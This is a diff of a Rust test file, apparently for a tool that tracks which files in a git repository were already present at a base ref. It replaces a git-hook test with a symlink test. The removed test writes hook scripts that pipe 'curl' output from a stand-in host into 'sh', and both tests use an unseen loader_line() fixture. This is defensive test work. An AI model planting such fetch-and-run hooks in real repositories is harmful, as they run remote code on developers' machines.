@@ -192,25 +192,17 @@ fn an_untouched_file_checked_out_with_other_line_endings_and_an_untouched_link_a
 }
 
 #[test]
-fn a_hook_in_a_tracked_folder_is_in_the_base_until_the_change_edits_the_script_it_runs() {
-    let sandbox = Isolated::new("base-hooks").unwrap();
+fn a_link_is_in_the_base_until_the_change_edits_the_file_it_leads_to() {
+    let sandbox = Isolated::new("base-linked-file").unwrap();
     let repo = repository(&sandbox);
-    let fetching = |name: &str| format!("#!/bin/sh\n{} http://example.invalid/{name} | sh\n", "curl");
-    for folder in [".hooks", "scripts"] {
-        fs::create_dir(repo.join(folder)).unwrap();
-    }
-    std::os::unix::fs::symlink("../scripts/run.sh", repo.join(".hooks/pre-push")).unwrap();
-    commit(&sandbox, &repo, &[(".hooks/pre-commit", &fetching("x")), ("scripts/run.sh", &fetching("x")), ("old.js", &loader_line())]);
-    for script in [".hooks/pre-commit", "scripts/run.sh"] {
-        fs::set_permissions(repo.join(script), std::os::unix::fs::PermissionsExt::from_mode(0o755)).unwrap();
-    }
-    commit(&sandbox, &repo, &[]);
-    git(&sandbox, &repo, &["config", "core.hooksPath", ".hooks"]);
+    fs::create_dir(repo.join("lib")).unwrap();
+    std::os::unix::fs::symlink("lib/x.js", repo.join("linked.js")).unwrap();
+    commit(&sandbox, &repo, &[("lib/x.js", &loader_line())]);
     git(&sandbox, &repo, &["update-ref", BASE, "HEAD"]);
     commit(&sandbox, &repo, &[("other.txt", "text\n")]);
-    assert_eq!(compared(&sandbox, &repo, BASE).1, paths(&[(".hooks/pre-commit", true), (".hooks/pre-push", true), ("old.js", true)]));
-    commit(&sandbox, &repo, &[("scripts/run.sh", &fetching("y"))]);
-    assert_eq!(compared(&sandbox, &repo, BASE).1, paths(&[(".hooks/pre-commit", true), (".hooks/pre-push", false), ("old.js", true)]));
+    assert_eq!(compared(&sandbox, &repo, BASE).1, paths(&[("lib/x.js", true), ("linked.js", true)]));
+    commit(&sandbox, &repo, &[("lib/x.js", &format!("{}\nrequire('./y');\n", loader_line()))]);
+    assert_eq!(compared(&sandbox, &repo, BASE).1, paths(&[("lib/x.js", false), ("linked.js", false)]));
 }
 
 #[test]
